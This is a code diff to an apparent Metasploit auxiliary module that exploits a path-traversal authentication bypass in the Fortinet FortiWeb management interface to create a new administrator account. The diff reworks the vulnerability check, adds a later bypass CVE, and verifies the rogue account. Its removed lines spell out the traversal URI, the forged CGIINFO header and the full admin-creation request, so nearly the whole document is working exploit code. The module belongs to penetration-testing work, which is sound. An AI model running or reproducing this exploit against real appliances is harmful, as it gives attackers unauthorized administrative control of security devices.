@@ -5,7 +5,7 @@
 
 class MetasploitModule < Msf::Auxiliary
 
-  include Msf::Exploit::Remote::HttpClient
+  include Msf::Exploit::Remote::HTTP::FortiWeb
   include Msf::Auxiliary::Report
   prepend Msf::Exploit::Remote::AutoCheck
 
@@ -15,30 +15,34 @@ class MetasploitModule < Msf::Auxiliary
         info,
         'Name' => 'Fortinet FortiWeb create new local admin',
         'Description' => %q{
-          This auxiliary module exploits an authentication bypass via path traversal vulnerability in the Fortinet
-          FortiWeb management interface to create a new local administrator user account. This vulnerability affects the
-          following versions:
-
-          * FortiWeb 8.0.0 through 8.0.1 (Patched in 8.0.2 and above)
-          * FortiWeb 7.6.0 through 7.6.4 (Patched in 7.6.5 and above)
-          * FortiWeb 7.4.0 through 7.4.9 (Patched in 7.4.10 and above)
-          * FortiWeb 7.2.0 through 7.2.11 (Patched in 7.2.12 and above)
-          * FortiWeb 7.0.0 through 7.0.11 (Patched in 7.0.12 and above)
+          This module exploits path confusion in the Fortinet FortiWeb management interface
+          to create a local administrator. CVE-2025-64446 affects 8.0.0-8.0.1,
+          7.6.0-7.6.4, 7.4.0-7.4.9, 7.2.0-7.2.11, and 7.0.0-7.0.11.
+          CVE-2026-142383 bypasses the original fix and affects 8.0.2-8.0.5,
+          7.6.5-7.6.9, 7.4.10-7.4.13, and 7.2.12. The latter vulnerability is
+          fixed in 8.0.6, 7.6.10, 7.4.14, and 7.2.13. Unsupported 6.x firmware
+          can also expose the original bypass. The check reads protected system
+          information without creating an account.
         },
         'License' => MSF_LICENSE,
         'Author' => [
           'Defused', # PoC from honeypot
           'sfewer-r7', # MSF module
+          'Gwendal Guegniaud', # CVE-2026-142383 discovery
+          'Pouya Darabi', # CVE-2026-142383 public PoC
         ],
         'References' => [
           ['CVE', '2025-64446'],
+          ['CVE', '2026-142383'],
           ['EDB', '52495'],
           ['EDB', '52502'],
           ['URL', 'https://x.com/defusedcyber/status/1975242250373517373'], # Original PoC posted online
           ['URL', 'https://github.com/watchtowrlabs/watchTowr-vs-Fortiweb-AuthBypass'], # PoC
           ['URL', 'https://www.pwndefend.com/2025/11/13/suspected-fortinet-zero-day-exploited-in-the-wild/'],
           ['URL', 'https://www.rapid7.com/blog/post/etr-critical-vulnerability-in-fortinet-fortiweb-exploited-in-the-wild/'],
-          ['URL', 'https://www.fortiguard.com/psirt/FG-IR-25-910'] # Vendor Advisory
+          ['URL', 'https://www.fortiguard.com/psirt/FG-IR-25-910'], # Original vendor advisory
+          ['URL', 'https://fortiguard.fortinet.com/psirt/FG-IR-26-280'], # CVE-2026-142383 vendor advisory
+          ['URL', 'https://github.com/pouyadarabi/CVE-2026-142383']
         ],
         'DisclosureDate' => '2025-11-14',
         'DefaultOptions' => {
@@ -48,8 +52,11 @@ class MetasploitModule < Msf::Auxiliary
         'Notes' => {
           'Stability' => [CRASH_SAFE],
           'Reliability' => [],
-          'SideEffects' => [IOC_IN_LOGS],
-          'RelatedModules' => ['exploit/linux/http/fortinet_fortiweb_rce']
+          'SideEffects' => [IOC_IN_LOGS, CONFIG_CHANGES],
+          'RelatedModules' => [
+            'exploit/linux/http/fortinet_fortiweb_rce',
+            'exploit/linux/http/fortinet_fortiweb_wvs_rce'
+          ]
         }
       )
     )
@@ -62,116 +69,121 @@ class MetasploitModule < Msf::Auxiliary
 
     register_advanced_options(
       [
-        OptString.new('FORTIWEB_ACCESS_PROFILE', [ true, 'The access profile to use for the new admin account', 'prof_admin' ]),
-        OptString.new('FORTIWEB_DOMAIN', [ true, 'The domain to use for the new admin account', 'root' ]),
-        OptString.new('FORTIWEB_DEFAULT_ADMIN_ACCOUNT', [ true, 'The default FortiWeb admin account name', 'admin' ])
+        OptString.new('FORTIWEB_ACCESS_PROFILE', [ true, 'The access profile to use for the new admin account', FORTIWEB_DEFAULT_PROFILE ]),
+        OptString.new('FORTIWEB_DOMAIN', [ true, 'The domain to use for the new admin account', FORTIWEB_DEFAULT_VDOM ]),
+        OptString.new('FORTIWEB_DEFAULT_ADMIN_ACCOUNT', [ true, 'The default FortiWeb admin account name', FORTIWEB_DEFAULT_ADMIN ])
       ]
     )
   end
 
   def check
-    res = post_auth_bypass_request({ data: {} })
+    control = fortiweb_api_request(FORTIWEB_STATUS_PATH, bypass: false)
+    return Exploit::CheckCode::Unknown('The normal system status request did not respond') unless control
+    if control.code == 423 || fortiweb_api_error_code(control) == -20010
+      return Exploit::CheckCode::Unknown('The FortiWeb VM license prevents access to the management API')
+    end
+    unless [401, 403].include?(control.code)
+      return Exploit::CheckCode::Unknown("The normal system status request returned HTTP #{control.code}; unauthenticated denial was not established")
+    end
 
-    return Exploit::CheckCode::Unknown('Connection failed') unless res
+    res = auth_bypass_request(FORTIWEB_STATUS_PATH)
+    return Exploit::CheckCode::Unknown('The path confusion request did not respond') unless res
+    if res.code == 423 || fortiweb_api_error_code(res) == -20010
+      return Exploit::CheckCode::Unknown('The FortiWeb VM license prevents testing the authentication bypass')
+    end
+    if [401, 403].include?(res.code)
+      return Exploit::CheckCode::Safe("The path confusion request was denied (HTTP #{res.code})")
+    end
 
-    return Exploit::CheckCode::Safe('Received a 403 Forbidden response') if res.code == 403
+    version = fortiweb_version(res)
+    return Exploit::CheckCode::Unknown("The path confusion response did not identify FortiWeb (HTTP #{res.code})") unless version
 
-    j = JSON.parse(res.body)
-
-    # Tested against vulnerable FortiWeb versions 8.0.1, 7.4.8, 6.4.3, and 6.3.9
-    return Exploit::CheckCode::Appears('Authentication bypass succeeded on FortiWeb') if j.dig('results', 'errcode') == -56
-
-    Exploit::CheckCode::Unknown('Unexpected JSON results')
-  rescue JSON::ParserError
-    return Exploit::CheckCode::Unknown('Failed to parse JSON body')
+    cve = fortiweb_auth_bypass_cve(version)
+    report_auth_bypass(version)
+    Exploit::CheckCode::Vulnerable("Authentication bypass returned protected system information from FortiWeb #{version}#{" (#{cve})" if cve}")
+  rescue Rex::ConnectionError, ::Timeout::Error, ::OpenSSL::SSL::SSLError => e
+    elog('FortiWeb authentication bypass check failed', error: e)
+    Exploit::CheckCode::Unknown("The authentication bypass check failed: #{e.message}")
   end
 
   def run
-    request_data = {
-      data: {
-        'q_type' => 1,
-        'name' => datastore['NEW_USERNAME'],
-        'access-profile' => datastore['FORTIWEB_ACCESS_PROFILE'],
-        'access-profile_val' => '0',
-        'trusthostv4' => '0.0.0.0/0',
-        'trusthostv6' => '::/0',
-        'last-name' => '',
-        'first-name' => '',
-        'email-address' => '',
-        'phone-number' => '',
-        'mobile-number' => '',
-        'hidden' => 0,
-        'domains' => datastore['FORTIWEB_DOMAIN'],
-        'sz_dashboard' => -1,
-        'type' => 'local-user',
-        'type_val' => '0',
-        'admin-usergrp_val' => '0',
-        'wildcard_val' => '0',
-        'accprofile-override_val' => '0',
-        'sshkey' => '',
-        'passwd-set-time' => 0,
-        'history-password-pos' => 0,
-        'history-password0' => '',
-        'history-password1' => '',
-        'history-password2' => '',
-        'history-password3' => '',
-        'history-password4' => '',
-        'history-password5' => '',
-        'history-password6' => '',
-        'history-password7' => '',
-        'history-password8' => '',
-        'history-password9' => '',
-        'force-password-change' => 'disable',
-        'force-password-change_val' => '0',
-        'password' => datastore['NEW_PASSWORD']
-      }
-    }
-
-    res = post_auth_bypass_request(request_data)
-
-    return fail_with(Msf::Exploit::Failure::UnexpectedReply, 'Connection failed.') unless res
-
-    return fail_with(Msf::Exploit::Failure::NotVulnerable, 'Target does not appear vulnerable (403 Forbidden response)') if res.code == 403
-
-    unless res.code == 200
-      if res.headers['Content-Type'] == 'application/json'
-        begin
-          response_data = JSON.parse(res.body)
-          print_bad(response_data.to_s)
-        rescue JSON::ParserError
-          print_bad('failed to parse response JSON data')
-        end
-      end
-      return fail_with(Msf::Exploit::Failure::UnexpectedReply, "Target returned an unexpected response (#{res.code})")
+    username = datastore['NEW_USERNAME']
+    password = datastore['NEW_PASSWORD']
+    if admin_records.any? { |record| record['name'] == username }
+      fail_with(Msf::Exploit::Failure::BadConfig, 'NEW_USERNAME already exists; select a different administrator name')
     end
 
-    print_good("New admin account successfully created: #{datastore['NEW_USERNAME']}:#{datastore['NEW_PASSWORD']}")
+    request_data = fortiweb_admin_data(
+      username: username,
+      password: password,
+      access_profile: datastore['FORTIWEB_ACCESS_PROFILE'],
+      vdom: datastore['FORTIWEB_DOMAIN']
+    )
+    validate_api_response(post_auth_bypass_request(request_data), 'Creating the administrator')
 
-    print_good("Login via #{ssl ? 'https' : 'http'}://#{datastore['RHOSTS']}:#{datastore['RPORT']}#{normalize_uri(target_uri.path, 'login')}")
+    unless admin_records.any? { |record| record['name'] == username }
+      fail_with(Msf::Exploit::Failure::UnexpectedReply, 'The new administrator was not present in the CMDB response')
+    end
 
-    store_credentials(datastore['NEW_USERNAME'], datastore['NEW_PASSWORD'], Metasploit::Model::Login::Status::UNTRIED)
+    store_credentials(username, password, Metasploit::Model::Login::Status::UNTRIED, proof: 'Administrator creation verified through the FortiWeb CMDB API')
+    report_auth_bypass(fortiweb_version(auth_bypass_request(FORTIWEB_STATUS_PATH)))
+    print_good("New admin account successfully created: #{username}:#{password}")
+    print_good("Login via #{full_uri(normalize_uri(target_uri.path, 'login'))}")
   end
 
   def post_auth_bypass_request(request_data)
-    cgi_info = {
-      'username' => datastore['FORTIWEB_DEFAULT_ADMIN_ACCOUNT'],
-      'profname' => datastore['FORTIWEB_ACCESS_PROFILE'],
-      'vdom' => datastore['FORTIWEB_DOMAIN'],
-      'loginname' => datastore['FORTIWEB_DEFAULT_ADMIN_ACCOUNT']
-    }
+    auth_bypass_request(FORTIWEB_ADMIN_PATH, method: 'POST', data: request_data)
+  end
 
-    send_request_cgi(
-      'method' => 'POST',
-      'uri' => normalize_uri(target_uri.path, '/api/v2.0/cmdb/system/admin%3F/../../../../../cgi-bin/fwbcgi'),
-      'headers' => {
-        'CGIINFO' => Base64.strict_encode64(cgi_info.to_json)
-      },
-      'ctype' => 'application/json',
-      'data' => request_data.to_json
+  def auth_bypass_request(endpoint, method: 'GET', data: nil)
+    fortiweb_api_request(
+      endpoint,
+      method: method,
+      username: datastore['FORTIWEB_DEFAULT_ADMIN_ACCOUNT'],
+      access_profile: datastore['FORTIWEB_ACCESS_PROFILE'],
+      vdom: datastore['FORTIWEB_DOMAIN'],
+      data: data
     )
   end
 
-  def store_credentials(username, password, login_status)
+  def validate_api_response(res, operation)
+    fail_with(Msf::Exploit::Failure::Unreachable, "#{operation} failed: no response") unless res
+    error_code = fortiweb_api_error_code(res)
+    if res.code == 423 || error_code == -20010
+      fail_with(Msf::Exploit::Failure::NoAccess, "#{operation} failed: the FortiWeb VM license prevents management API access")
+    end
+    if [401, 403].include?(res.code)
+      fail_with(Msf::Exploit::Failure::NotVulnerable, "#{operation} failed: the authentication bypass was denied (HTTP #{res.code})")
+    end
+    unless res.code == 200 && (error_code.nil? || error_code == 0)
+      fail_with(Msf::Exploit::Failure::UnexpectedReply, "#{operation} failed: HTTP #{res.code}#{", API error #{error_code}" if error_code}")
+    end
+
+    res
+  end
+
+  def admin_records
+    res = validate_api_response(auth_bypass_request(FORTIWEB_ADMIN_PATH), 'Reading administrators')
+    records = fortiweb_admin_records(res)
+    fail_with(Msf::Exploit::Failure::UnexpectedReply, 'Reading administrators failed: the CMDB response did not contain administrator records') unless records
+
+    records
+  end
+
+  def report_auth_bypass(version)
+    cve = fortiweb_auth_bypass_cve(version)
+    report_service(host: rhost, port: rport, proto: 'tcp', name: ssl ? 'https' : 'http', info: "Fortinet FortiWeb#{" #{version}" if version}")
+    report_vuln(
+      host: rhost,
+      port: rport,
+      proto: 'tcp',
+      name: 'Fortinet FortiWeb management API authentication bypass',
+      refs: cve ? [cve] : [],
+      info: "An unauthenticated path confusion request accessed the protected FortiWeb API#{" on version #{version}" if version}"
+    )
+  end
+
+  def store_credentials(username, password, login_status, proof: nil)
     service_data = {
       address: datastore['RHOST'],
       port: datastore['RPORT'],
@@ -193,7 +205,8 @@ class MetasploitModule < Msf::Auxiliary
     login_data = {
       core: credential_core,
       last_attempted_at: DateTime.now,
-      status: login_status
+      status: login_status,
+      proof: proof
     }.merge(service_data)
 
     create_credential_login(login_data)
